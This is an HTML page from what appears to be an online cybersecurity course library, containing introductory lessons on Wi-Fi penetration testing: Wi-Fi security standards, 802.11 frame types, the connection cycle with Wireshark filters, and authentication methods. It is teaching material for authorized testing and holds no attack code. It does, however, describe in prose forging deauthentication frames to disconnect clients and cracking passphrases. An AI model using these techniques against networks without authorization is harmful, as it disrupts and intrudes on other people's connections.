@@ -1,0 +1,1781 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Wi-Fi Penetration Testing Basics · HTB Academy Library</title>
+<meta name="description" content="In today&#39;s interconnected world, WiFi networks have become ubiquitous, serving as the backbone of our digital connectivity. However, with this convenience comes the risk of security vulnerabilities that can be exploited…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Wi-Fi Penetration Testing Basics</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Wi-Fi Penetration Testing Basics</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=wi-fi-penetration-tester">Wi-Fi Penetration Tester</a><a class="badge cat-offensive" href="../../modules/?category=offensive">Offensive</a></div>
+    <h1>Wi-Fi Penetration Testing Basics</h1>
+    <p class="module-summary">In today&#39;s interconnected world, WiFi networks have become ubiquitous, serving as the backbone of our digital connectivity. However, with this convenience comes the risk of security vulnerabilities that can be exploited…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>17 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±69 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>27 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>15.248 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="wi-fi-penetration-testing-basics" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/wi-fi-penetration-testing-basics.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Wi-Fi Penetration Testing Basics Overview<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In today's interconnected world, WiFi networks have become ubiquitous, serving as the backbone of our digital connectivity. However, with this convenience comes the risk of security vulnerabilities that can be exploited by malicious actors. WiFi pentesting, or penetration testing, is a crucial process employed by cybersecurity professionals to assess the security posture of WiFi networks. By systematically evaluating passphrases, configurations, infrastructure, and client devices, WiFi pentesters uncover potential weaknesses and vulnerabilities that could compromise network security. In this module, we'll explore the fundamental principles of WiFi pentesting, covering key aspects of the process and highlighting essential techniques used to assess and enhance the security of WiFi networks.</p>
+<h3 id="section-1-h3-1" class="anchored">Wi-Fi Authentication Types</h3>
+<p>WiFi authentication types are crucial for securing wireless networks and protecting data from unauthorized access. The main types include WEP, WPA, WPA2, and WPA3, each progressively enhancing security standards.</p>
+<p><img class="md-image" src="../../assets/media/fc/fc851b35d9225fa6.webp" alt="Flowchart of WiFi Security showing authentication types: WEP, WPA, WPA2, and WPA3. WPA2 splits into Personal and Enterprise, with Enterprise further dividing into EAP-TTLS/PAP and PEAP-MSCHAPv2. WPA3 splits into Personal and Enterprise, with Enterprise leading to EAP-TLS, culminating in Certificate-Based Authentication (CBA)." width="1440" height="1286" loading="lazy" decoding="async" data-full="../../assets/media/fc/fc851b35d9225fa6.webp" data-caption="Flowchart of WiFi Security showing authentication types: WEP, WPA, WPA2, and WPA3. WPA2 splits into Personal and Enterprise, with Enterprise further dividing into EAP-TTLS/PAP and PEAP-MSCHAPv2. WPA3 splits into Personal and Enterprise, with Enterprise leading to EAP-TLS, culminating in Certificate-Based Authentication (CBA)."></p>
+<ul>
+<li><code>WEP (Wired Equivalent Privacy)</code>: The original WiFi security protocol, WEP, provides basic encryption but is now considered outdated and insecure due to vulnerabilities that make it easy to breach.</li>
+<li><code>WPA (WiFi Protected Access)</code>: Introduced as an interim improvement over WEP, WPA offers better encryption through TKIP (Temporal Key Integrity Protocol), but it is still less secure than newer standards.</li>
+<li><code>WPA2 (WiFi Protected Access II)</code>: A significant advancement over WPA, WPA2 uses AES (Advanced Encryption Standard) for robust security. It has been the standard for many years, providing strong protection for most networks.</li>
+<li><code>WPA3 (WiFi Protected Access III)</code>: The latest standard, WPA3, enhances security with features like individualized data encryption and more robust password-based authentication, making it the most secure option currently available.</li>
+</ul>
+<p>When we look to get started on our path of becoming wireless penetration testers, we should always consider the fundamental skills required for us to be successful. Knowing these skills can ensure that we do not get lost along the way when we are exploring many different authentication mechanisms and protections. After all, although wi-fi is one of the most available areas of perimeter security for our exploitation, it presents difficulty to even some of the most seasoned veterans.</p>
+<p>A WiFi penetration test comprises the following four key components:</p>
+<ul>
+<li>Assessing passphrases for strength and security</li>
+<li>Analyzing configuration settings to identify vulnerabilities</li>
+<li>Probing the network infrastructure for weaknesses</li>
+<li>Testing client devices for potential security flaws</li>
+</ul>
+<p>Let's delve into a detailed discussion of these four crucial components.</p>
+<ol>
+<li>
+<p><code>Evaluating Passphrases</code>: This involves assessing the strength and security of WiFi network passwords or passphrases. Pentesters employ various techniques, such as dictionary attacks, brute force attacks, and password cracking tools, to evaluate the resilience of passphrases against unauthorized access.</p>
+</li>
+<li>
+<p><code>Evaluating Configuration</code>: Pentesters analyze the configuration settings of WiFi routers and access points to identify potential security vulnerabilities. This includes scrutinizing encryption protocols, authentication methods, network segmentation, and other configuration parameters to ensure they adhere to best security practices.</p>
+</li>
+<li>
+<p><code>Testing the Infrastructure</code>: This phase focuses on probing the robustness of the WiFi network infrastructure. Pentesters conduct comprehensive assessments to uncover weaknesses in network architecture, device configurations, firmware versions, and implementation flaws that could be exploited by attackers to compromise the network.</p>
+</li>
+<li>
+<p><code>Testing the Clients</code>: Pentesters evaluate the security posture of WiFi clients, such as laptops, smartphones, and IoT devices, that connect to the network. This involves testing for vulnerabilities in client software, operating systems, wireless drivers, and network stack implementations to identify potential entry points for attackers.</p>
+</li>
+</ol>
+<p>By systematically evaluating these aspects, pentesters can identify and mitigate security risks, strengthen defenses, and enhance the overall security posture of WiFi networks.</p>
+<div class="card bg-light">
+    <div class="card-body">
+	  <p class="mb-0">Note: After spawning, please wait <code>3</code>-<code>4</code> minutes before connecting to the target(s).</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>802.11 Frames and Types<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In order to understand 802.11 traffic better, we can dive into frame construction, types, and subtypes. In 802.11 communications, there are a few different frame types utilized for different actions. These actions are all a part of the connection cycle, and standard communications for these wireless networks. Many of our attacks utilize packet crafting/forging techniques. We look to forge these same frames to perform actions like disconnecting a client device from the network with a deauthentication/disassociation request.</p>
+<h4>The IEEE 802.11 MAC Frame</h4>
+<p>All 802.11 frames utilize the MAC frame. This frame is the foundation for all other fields and actions that are performed between the client and access point, and even in ad-hoc networks. The MAC data frame consists of 9 fields.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Field</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Frame Control</td>
+<td>This field contains tons of information such as type, subtype, protocol version, to ds (distribution system), from DS, Order, etcetera.</td>
+</tr>
+<tr>
+<td>Duration/ID</td>
+<td>This ID clarifies the amount of time in which the wireless medium is occupied.</td>
+</tr>
+<tr>
+<td>Address 1, 2, 3, and 4</td>
+<td>These fields clarify the MAC addresses involved in the communication, but they could mean different things depending on the origin of the frame. These tend to include the BSSID of the access point and the client MAC address, among others.</td>
+</tr>
+<tr>
+<td>SC</td>
+<td>The sequence control field allows additional capabilities to prevent duplicate frames.</td>
+</tr>
+<tr>
+<td>Data</td>
+<td>Simply put, this field is responsible for the data that is transmitted from the sender to the receiver.</td>
+</tr>
+<tr>
+<td>CRC</td>
+<td>The cyclic redundancy check contains a 32-bit checksum for error detection.</td>
+</tr>
+</tbody>
+</table></div><h4>IEEE 802.11 Frame Types</h4>
+<p>IEEE frames can be put into different categories for what they do and what actions they are involved in. Generally speaking, we have the following types among some others. These codes can help us when filtering Wireshark traffic.</p>
+<ol>
+<li><code>Management (00):</code> These frames are used for management and control, and allowing the access point and client to control the active connection.</li>
+<li><code>Control (01):</code> Control frames are used for managing the transmission and reception of data frames within wi-fi networks. We can consider them like a sense of quality control.</li>
+<li><code>Data (10):</code> Data frames are used to contain data for transmission.</li>
+</ol>
+<h4>Management Frame Sub-Types</h4>
+<p>Primarily, for wi-fi penetration testing, we focus on management frames. These frames after all are used to control the connection between the access point and client. As such we can dive into each one, and what they are responsible for.</p>
+<p>If we look to filter them in Wireshark, we would specify type <code>00</code> and subtypes like the following.</p>
+<ol>
+<li><code>Beacon Frames (1000)</code></li>
+<li><code>Probe Request (0100) and Probe Response (0101)</code></li>
+<li><code>Authentication Request and Response (1011)</code></li>
+<li><code>Association/Reassociation Request and Responses (0000, 0001, 0010, 0011)</code></li>
+<li><code>Disassociation/Deauthentication (1010, 1100)</code></li>
+</ol>
+<h4>1. Beacon Frames</h4>
+<p>Beacon frames are primarily used by the access point to communicate its presence to the client or station. It includes information such as supported ciphers, authentication types, its SSID, and supported data rates among others.</p>
+<h4>2. Probe Requests and Responses</h4>
+<p>The probe request and response process exist to allow the client to discover nearby access points. Simply put, if a network is hidden or not hidden, a client will send a probe request with the SSID of the access point. The access point will then respond with information about itself for the client.</p>
+<h4>3. Authentication Request and Response</h4>
+<p>Authentication requests are sent by the client to the access point to begin the connection process. These frames are primarily used to identify the client to the access point.</p>
+<h4>4. Association/Reassociation Requests</h4>
+<p>After sending an authentication request and undergoing the authentication process, the client sends an association request to the access point. The access point then responds with an association response to indicate whether the client is able to associate with it or not.</p>
+<h4>5. Disassociation/Deauthentication Frames</h4>
+<p>Disassociation and Deauthentication frames are sent from the access point to the client. Similar to their inverse frames (association and authentication), they are designed to terminate the connection between the access point and the client. These frames additionally contain what is known as a reason code. This reason code indicates why the client is being disconnected from the access point. We utilize crafting these frames for many handshake captures and denial of service based attacks during wi-fi penetration testing efforts.</p>
+<hr>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>The Connection Cycle<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Now that IEEE 802.11 frame types and management frame sub-types have been reviewed, let's examine the typical connection process between clients and access points, known as the <code>connection cycle</code>. We will focus on basic WPA2 authentication, although this process may vary depending on the Wi-Fi standard in use. However, the general connection cycle follows this sequence.</p>
+<ol>
+<li><code>Beacon Frames</code></li>
+<li><code>Probe Request and Response</code></li>
+<li><code>Authentication Request and Response</code></li>
+<li><code>Association Request and Response</code></li>
+<li><code>Some form of handshake or other security mechanism</code></li>
+<li><code>Disassociation/Deauthentication</code></li>
+</ol>
+<p>To better understand this process, the raw network traffic can be examined in Wireshark. After successfully capturing a valid handshake, the capture file can then be opened in Wireshark for detailed analysis.</p>
+<p>Beacon frames from the access point can be identified using the following Wireshark filter:</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 8)</code></p>
+<p><img class="md-image" src="../../assets/media/d2/d24d9796bc815222.webp" alt="Wireshark capture showing multiple 802.11 Beacon frames from source 'Cisco-Li_82:b2:55' to 'Broadcast', with SSID 'Coherer'." width="1208" height="323" loading="lazy" decoding="async" data-full="../../assets/media/d2/d24d9796bc815222.webp" data-caption="Wireshark capture showing multiple 802.11 Beacon frames from source 'Cisco-Li_82:b2:55' to 'Broadcast', with SSID 'Coherer'."></p>
+<p>Probe request frames from the client can be identified using the following Wireshark filter:</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 4)</code></p>
+<p><img class="md-image" src="../../assets/media/e8/e83d5c7bb61b0a41.webp" alt="Wireshark capture showing 802.11 Probe Requests from source 'Apple_82:36:3a' to 'Broadcast', with SSID 'Coherer'." width="996" height="167" loading="lazy" decoding="async" data-full="../../assets/media/e8/e83d5c7bb61b0a41.webp" data-caption="Wireshark capture showing 802.11 Probe Requests from source 'Apple_82:36:3a' to 'Broadcast', with SSID 'Coherer'."></p>
+<p>Probe response frames from the access point can be identified using the following Wireshark filter:</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 5)</code></p>
+<p><img class="md-image" src="../../assets/media/0a/0a8cce336e7ff5cc.webp" alt="Wireshark capture showing 802.11 Probe Responses from source 'Cisco-Li_82:b2:55' to destination 'Apple_82:36:3a', with SSID 'Coherer'." width="1078" height="186" loading="lazy" decoding="async" data-full="../../assets/media/0a/0a8cce336e7ff5cc.webp" data-caption="Wireshark capture showing 802.11 Probe Responses from source 'Cisco-Li_82:b2:55' to destination 'Apple_82:36:3a', with SSID 'Coherer'."></p>
+<p>The authentication process between the client and the access point can be observed using the following Wireshark filter:</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 11)</code></p>
+<p><img class="md-image" src="../../assets/media/24/24fc9721a99afe0e.webp" alt="Wireshark capture showing 802.11 Authentication frames between 'Apple_82:36:3a' and 'Cisco-Li_82:b2:55'." width="1000" height="186" loading="lazy" decoding="async" data-full="../../assets/media/24/24fc9721a99afe0e.webp" data-caption="Wireshark capture showing 802.11 Authentication frames between 'Apple_82:36:3a' and 'Cisco-Li_82:b2:55'."></p>
+<p>After the authentication process is complete, the station's association request can be viewed using the following Wireshark filter:</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 0)</code></p>
+<p><img class="md-image" src="../../assets/media/d6/d67c526ed5e93641.webp" alt="Wireshark capture showing 802.11 Association Response from 'Cisco-Li_82:b2:55' to 'Apple_82:36:3a', with SSID 'Coherer'." width="1077" height="188" loading="lazy" decoding="async" data-full="../../assets/media/d6/d67c526ed5e93641.webp" data-caption="Wireshark capture showing 802.11 Association Response from 'Cisco-Li_82:b2:55' to 'Apple_82:36:3a', with SSID 'Coherer'."></p>
+<p>The access point's association response can be viewed using the following Wireshark filter:</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 1)</code></p>
+<p><img class="md-image" src="../../assets/media/30/305d4afa4900acb4.webp" alt="Wireshark capture showing 802.11 Association Response from 'Cisco-Li_82:b2:55' to 'Apple_82:36:3a'." width="1024" height="215" loading="lazy" decoding="async" data-full="../../assets/media/30/305d4afa4900acb4.webp" data-caption="Wireshark capture showing 802.11 Association Response from 'Cisco-Li_82:b2:55' to 'Apple_82:36:3a'."></p>
+<p>If the example network uses WPA2, the EAPOL (handshake) frames can be viewed using the following Wireshark filter:</p>
+<p><code>eapol</code></p>
+<p><img class="md-image" src="../../assets/media/cf/cf16b3b339a193f7.webp" alt="Wireshark capture showing EAPOL key exchange between 'Cisco-Li_82:b2:55' and 'Apple_82:36:3a', with messages 1 to 4 of 4." width="838" height="238" loading="lazy" decoding="async" data-full="../../assets/media/cf/cf16b3b339a193f7.webp" data-caption="Wireshark capture showing EAPOL key exchange between 'Cisco-Li_82:b2:55' and 'Apple_82:36:3a', with messages 1 to 4 of 4."></p>
+<p>Once the connection process is complete, the termination of the connection can be viewed by identifying which party (client or access point) initiated the disconnection. This can be done using the following Wireshark filter to capture Disassociation frames (10) or Deauthentication frames (12).</p>
+<p><code>(wlan.fc.type == 0) &amp;&amp; (wlan.fc.type_subtype == 12) or (wlan.fc.type_subtype == 10)</code></p>
+<p><img class="md-image" src="../../assets/media/4b/4b7c75893f0e26eb.webp" alt="Wireshark capture showing 802.11 Disassociate frame from 'Apple_82:36:3a' to 'Cisco-Li_82:b2:55'." width="914" height="223" loading="lazy" decoding="async" data-full="../../assets/media/4b/4b7c75893f0e26eb.webp" data-caption="Wireshark capture showing 802.11 Disassociate frame from 'Apple_82:36:3a' to 'Cisco-Li_82:b2:55'."></p>
+<p>Now that we know a little about the types of frames, in the next section, we will explore the different authentication methods and cover the basic connection cycle between the client and the access point.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Authentication Methods<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are two primary authentication systems commonly used in WiFi networks: <code>Open System Authentication</code> and <code>Shared Key Authentication</code>.</p>
+<p><img class="md-image" src="../../assets/media/66/66045a151dfa621d.webp" alt="Flowchart of Authentication Methods: Open Key and Shared Key. Open Key includes WEP, which is obsolete and uses RC4 and CRC-32. Shared Key includes WPA, using TKIP and MIC, and 802.11i/WPA2, using AES and CCM." width="1440" height="896" loading="lazy" decoding="async" data-full="../../assets/media/66/66045a151dfa621d.webp" data-caption="Flowchart of Authentication Methods: Open Key and Shared Key. Open Key includes WEP, which is obsolete and uses RC4 and CRC-32. Shared Key includes WPA, using TKIP and MIC, and 802.11i/WPA2, using AES and CCM."></p>
+<ul>
+<li>
+<p><code>Open System Authentication</code> is straightforward and does not require any shared secret or credentials for initial access. This type of authentication is typically used in open networks where no password is needed, allowing any device to connect to the network without prior verification.</p>
+</li>
+<li>
+<p><code>Shared Key Authentication</code>, as the name suggests, involves the use of a shared key. In this system, both the client and the access point verify each other's identities by computing a challenge-response mechanism based on the shared key.</p>
+</li>
+</ul>
+<p>While many other methods exist, especially in <code>Enterprise</code> environments or with advanced protocols like <code>WPA3</code> and <code>Enhanced Open</code>, these two are the most prevalent.</p>
+<hr>
+<h3 id="section-4-h3-1" class="anchored">Open System Authentication</h3>
+<p>As the name implies, open system authentication does not require any shared secret or credentials right away. This authentication type is commonly found for open networks that do not require a password. For Open System Authentication, it tends to follow this order:</p>
+<ol>
+<li>The client (station) sends an authentication request to the access point to begin the authentication process.</li>
+<li>The access point then sends the client back an authentication response, which indicates whether the authentication was accepted.</li>
+<li>The client then sends the access point an association request.</li>
+<li>The access point then responds with an association response to indicate whether the client can stay connected.</li>
+</ol>
+<p><img class="md-image" src="../../assets/media/a1/a17a0f4c0e333802.webp" alt="Diagram showing communication between Client and AP: Authentication Request, Authentication Response, Association Request, and Association Response." width="1440" height="571" loading="lazy" decoding="async" data-full="../../assets/media/a1/a17a0f4c0e333802.webp" data-caption="Diagram showing communication between Client and AP: Authentication Request, Authentication Response, Association Request, and Association Response."></p>
+<p>As shown in the image above, Open System Authentication does not require any credentials or authentication. Devices can connect directly to the network without needing to enter a password, making it convenient for public or guest networks where ease of access is a priority.</p>
+<p>While Open System Authentication is convenient for public or guest networks, Shared Key Authentication offers an additional layer of security by ensuring that only devices with the correct key can access the network.</p>
+<hr>
+<h3 id="section-4-h3-2" class="anchored">Shared Key Authentication</h3>
+<p>On the other hand shared key authentication does involve a shared key, as the name implies. In this authentication system, the client and access point prove their identities through the computation of a challenge. This method is often associated with  Wired Equivalent Privacy (<code>WEP</code>) and Wi-Fi Protected Access (<code>WPA</code>). It provides a basic level of security through the use of a pre-shared key.</p>
+<p><img class="md-image" src="../../assets/media/4e/4e280b3a3577a181.webp" alt="Table of Shared Key Authentication Methods: WEP uses pre-shared key, RC4, CRC-32, and is weak. WPA uses PSK or 802.1x, TKIP, MIC, and is strong. 802.11i/WPA2 uses PSK or 802.1x, AES, CCMP, and is stronger." width="1440" height="536" loading="lazy" decoding="async" data-full="../../assets/media/4e/4e280b3a3577a181.webp" data-caption="Table of Shared Key Authentication Methods: WEP uses pre-shared key, RC4, CRC-32, and is weak. WPA uses PSK or 802.1x, TKIP, MIC, and is strong. 802.11i/WPA2 uses PSK or 802.1x, AES, CCMP, and is stronger."></p>
+<hr>
+<h4>Authentication with WEP</h4>
+<ol>
+<li><code>Authentication request:</code> Initially, as it goes, the client sends the access point an authentication request.</li>
+<li><code>Challenge:</code> The access point then responds with a custom authentication response which includes challenge text for the client.</li>
+<li><code>Challenge Response:</code> The client then responds with the encrypted challenge, which is encrypted with the WEP key.</li>
+<li><code>Verification:</code> The AP then decrypts this challenge and sends back either an indication of success or failure.</li>
+</ol>
+<p><img class="md-image" src="../../assets/media/ae/aef5f348ec5d85a3.webp" alt="Diagram showing communication between Client and AP: Authentication Request, Challenge, Challenge Response, and Confirm Success/Failure." width="1440" height="571" loading="lazy" decoding="async" data-full="../../assets/media/ae/aef5f348ec5d85a3.webp" data-caption="Diagram showing communication between Client and AP: Authentication Request, Challenge, Challenge Response, and Confirm Success/Failure."></p>
+<hr>
+<h4>Authentication with WPA</h4>
+<p>On the flip side, WPA utilizes a form of authentication that includes a four-way handshake. Commonly, this replaces the association process with more verbose verification, and in the case of WPA3, the authentication portion is even crazier for the pairwise key generation. From a high level, this is performed like the following.</p>
+<ol>
+<li><code>Authentication Request:</code> The client sends an authentication request to the AP to initiate the authentication process.</li>
+<li><code>Authentication Response:</code> The AP responds with an authentication response, which indicates that it is ready to proceed with authentication.</li>
+<li><code>Pairwise Key Generation:</code> The client and the AP then calculate the PMK from the PSK (password).</li>
+<li><code>Four-Way Handshake:</code> The client and access point then undergo each step of the four way handshake, which involves nonce exchange, derivation, among other actions to verify that the client and AP truly know the PSK.</li>
+</ol>
+<p><img class="md-image" src="../../assets/media/c4/c4fd30a8d892428d.webp" alt="Diagram showing communication between Client and AP: Authentication Request, Authentication Response, Pairwise Key Generation, and 4-Way Handshake." width="1439" height="571" loading="lazy" decoding="async" data-full="../../assets/media/c4/c4fd30a8d892428d.webp" data-caption="Diagram showing communication between Client and AP: Authentication Request, Authentication Response, Pairwise Key Generation, and 4-Way Handshake."></p>
+<p>Shared key authentication type also involves <a href="https://documentation.meraki.com/MR/Wi-Fi_Basics_and_Best_Practices/WPA3_Encryption_and_Configuration_Guide" target="_blank" rel="noopener noreferrer">WPA3</a>, the latest and most secure WiFi security standard. WPA3 introduces significant improvements over its predecessors, including more robust encryption and enhanced protection against brute force attacks. One of its key features is <code>Simultaneous Authentication of Equals (SAE)</code>, which replaces the <code>Pre-Shared Key (PSK)</code> method used in WPA2, providing better protection for passwords and individual data sessions.</p>
+<p>Despite its advantages, WPA3 adoption has been slower due to hardware restrictions. Many existing devices do not support WPA3 and require firmware updates or replacements to be compatible. This creates a barrier to widespread implementation, particularly in environments with a large number of legacy devices. Consequently, while WPA3 offers superior security, its use is not yet widespread, and many networks continue to rely on older standards like WPA2 until the necessary hardware upgrades become more accessible and affordable.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Moving On</h2>
+<p>In this section, we discussed various authentication types. We explored their unique characteristics, security features, and the evolution of these protocols to address emerging threats.</p>
+<p>In the next section, we will focus on WiFi interfaces. We will cover several important aspects, including how to:</p>
+<ul>
+<li>Adjust signal strength</li>
+<li>Change frequency and channel settings</li>
+<li>Modify region settings</li>
+<li>Check driver capabilities</li>
+<li>Scan for available WiFi networks</li>
+</ul>
+<p>Understanding these elements will enable us to optimize and troubleshoot our wireless connections more effectively. This comprehensive approach will ensure that our networks operate smoothly and efficiently, meeting our specific needs and adapting to different environments.</p>
+</div></section>
